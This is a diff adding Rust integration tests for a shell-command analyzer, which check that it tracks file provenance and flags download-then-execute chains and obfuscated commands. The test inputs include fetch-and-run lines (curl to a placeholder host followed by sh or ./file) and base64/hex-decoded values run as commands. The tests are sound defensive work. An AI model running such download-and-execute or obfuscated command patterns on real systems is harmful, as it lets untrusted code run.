@@ -1,0 +1,241 @@
+//! Send inert text to the analyzers. No fixture is a shell program on disk.
+use serde_json::Value;
+use std::{
+    io::Write,
+    process::{Command, Stdio},
+};
+
+fn review(text: &str, concrete: bool) -> Value {
+    let home = tempfile::tempdir().unwrap();
+    let mut cmd = if concrete {
+        let mut cmd = Command::new(env!("CARGO_BIN_EXE_sheath"));
+        cmd.args(["analyze", "--json", "--", text]);
+        cmd
+    } else {
+        let mut cmd = Command::new(env!("CARGO_BIN_EXE_unpipe"));
+        cmd.args(["--json", "-"]);
+        cmd
+    };
+    let mut child = cmd
+        .current_dir(home.path())
+        .env("HOME", home.path())
+        .env_remove("SHEATH_POLICY")
+        .stdin(Stdio::piped())
+        .stdout(Stdio::piped())
+        .stderr(Stdio::piped())
+        .spawn()
+        .unwrap();
+    if !concrete {
+        child
+            .stdin
+            .take()
+            .unwrap()
+            .write_all(text.as_bytes())
+            .unwrap();
+    }
+    let result = child.wait_with_output().unwrap();
+    assert!(result.status.success(), "{result:?}");
+    let report: Value = serde_json::from_slice(&result.stdout).unwrap();
+    for (id, record) in records(&report).iter().enumerate() {
+        assert_eq!(record["id"], id);
+        assert!(
+            record["inputs"]
+                .as_array()
+                .unwrap()
+                .iter()
+                .all(|i| i.as_u64().unwrap() < id as u64)
+        );
+    }
+    report
+}
+fn records(report: &Value) -> &[Value] {
+    report["provenance"]["records"].as_array().unwrap()
+}
+fn download_execution(report: &Value) -> Option<&str> {
+    report["findings"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .find(|f| f["kind"] == "download_execution")
+        .and_then(|f| f["severity"].as_str())
+}
+
+// Walk back only from the final command. Unrelated nodes earlier in the
+// report cannot make this assertion pass.
+fn lineage(report: &Value) -> Vec<&str> {
+    let graph = records(report);
+    let op = report["operations"].as_array().unwrap().last().unwrap();
+    let mut reached = vec![false; graph.len()];
+    for id in op["provenance"].as_array().unwrap() {
+        reached[id.as_u64().unwrap() as usize] = true;
+    }
+    let mut result = vec![];
+    for (id, node) in graph.iter().enumerate().rev() {
+        if reached[id] {
+            result.push(node["operation"].as_str().unwrap());
+            for input in node["inputs"].as_array().unwrap() {
+                reached[input.as_u64().unwrap() as usize] = true;
+            }
+        }
+    }
+    result.reverse();
+    result
+}
+
+#[test]
+fn transferred_origin_reaches_execution_but_replacement_and_deletion_clear_it() {
+    let prefix = "curl -o input https://example.invalid/demo; cp input other; mv other final";
+    for concrete in [false, true] {
+        let report = review(&format!("{prefix}; ./final"), concrete);
+        assert_eq!(download_execution(&report), Some("high"));
+        let chain = lineage(&report);
+        for operation in ["download", "copy", "move"] {
+            assert!(chain.contains(&operation), "{chain:?}");
+        }
+        for suffix in [
+            "./other",
+            "echo replacement >final; ./final",
+            "rm final; ./final",
+            "cp local final; ./final",
+        ] {
+            let report = review(&format!("{prefix}; {suffix}"), concrete);
+            assert_eq!(download_execution(&report), None, "{suffix}");
+            assert!(!lineage(&report).contains(&"download"));
+        }
+    }
+}
+
+#[test]
+fn uncertain_branches_preserve_both_sources_and_mark_possible() {
+    let report = review(
+        r#"if test "$mode" = a; then curl -o tool https://example.invalid/a; else curl -o tool https://example.invalid/b; fi; sh <tool"#,
+        false,
+    );
+    let chain = lineage(&report);
+    assert_eq!(download_execution(&report), Some("critical"));
+    assert_eq!(
+        chain.iter().filter(|v| **v == "download").count(),
+        2,
+        "{chain:?}"
+    );
+    assert!(
+        records(&report)
+            .iter()
+            .any(|n| n["operation"] == "branch" && n["possible"] == true)
+    );
+    let report = review(
+        r#"curl -o tool https://example.invalid/a; if test "$mode" = a; then echo replacement >tool; fi; ./tool"#,
+        false,
+    );
+    assert_eq!(download_execution(&report), Some("high"));
+    assert!(lineage(&report).contains(&"branch"));
+}
+
+#[test]
+fn binary_layers_remain_symbolic_and_connected_through_groups() {
+    let report = review(
+        r#"data=$(printf '%s' "$unknown" | { base64 -d | xxd -r -p; } | gzip -dc | zstd -dc); echo "result=$data""#,
+        false,
+    );
+    let chain = lineage(&report);
+    for operation in [
+        "reference",
+        "printf",
+        "pipe",
+        "base64_decode",
+        "hex_decode",
+        "gzip_decompress",
+        "zstd_decompress",
+        "substitution",
+        "assignment",
+        "concatenate",
+    ] {
+        assert!(chain.contains(&operation), "{operation}: {chain:?}");
+    }
+    assert_ne!(report["severity"], "critical");
+    for node in records(&report) {
+        if matches!(
+            node["operation"].as_str(),
+            Some("base64_decode" | "hex_decode" | "gzip_decompress" | "zstd_decompress")
+        ) {
+            assert_eq!(node["unresolved"], true);
+        }
+    }
+}
+
+#[test]
+fn opaque_layers_used_as_a_command_remain_critical() {
+    // CF-05. Inert, deliberately invalid encoded data. Analyze only.
+    let text =
+        r#"one=$(printf test | base64 -d); two=$(echo "$one" | sed s/a/b/ | xxd -r -p); "$two""#;
+    for cli in [true, false] {
+        let report = review(text, cli);
+        let chain = lineage(&report);
+        assert!(chain.contains(&"base64_decode") && chain.contains(&"hex_decode"));
+        assert_eq!(report["severity"], "critical");
+        assert!(
+            report["operations"].as_array().unwrap().last().unwrap()["findings"]
+                .as_array()
+                .unwrap()
+                .iter()
+                .any(|k| k == "obfuscated_command")
+        );
+    }
+}
+
+#[test]
+fn redirected_and_filtered_values_retain_provenance() {
+    let report = review(
+        "curl https://example.invalid/demo > source; cat source | sed 's/a/b/' >dest; sh dest",
+        false,
+    );
+    assert_eq!(download_execution(&report), Some("critical"));
+    let chain = lineage(&report);
+    for operation in ["download", "write_file", "read_file", "filter"] {
+        assert!(chain.contains(&operation), "{chain:?}");
+    }
+}
+
+#[test]
+fn bounded_output_reports_incomplete_and_does_not_store_text_in_the_graph() {
+    let source = format!("x='{}'; echo \"$x\"", "private-value".repeat(500));
+    let report = review(&source, false);
+    assert_eq!(report["incomplete"], true);
+    assert_eq!(report["provenance"]["incomplete"], true);
+    assert!(!report["provenance"].to_string().contains("private-value"));
+}
+
+#[test]
+fn metadata_shares_file_origin_without_implying_execution() {
+    let report = review(
+        "{ curl https://example.invalid/tool; } >demo; xattr -c demo; chmod +x demo",
+        false,
+    );
+    let origin = records(&report)
+        .iter()
+        .find(|r| r["operation"] == "write_file")
+        .unwrap();
+    for op in report["operations"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .rev()
+        .take(2)
+    {
+        assert!(
+            op["provenance"].as_array().unwrap().contains(&origin["id"]),
+            "{op}"
+        );
+    }
+    assert_eq!(download_execution(&report), None);
+}
+
+#[test]
+fn continued_output_does_not_erase_file_origin() {
+    let report = review(
+        "curl https://example.invalid/tool >demo; echo text >>demo; sh demo",
+        false,
+    );
+    assert_eq!(download_execution(&report), Some("critical"));
+    assert!(lineage(&report).contains(&"append_file"));
+}
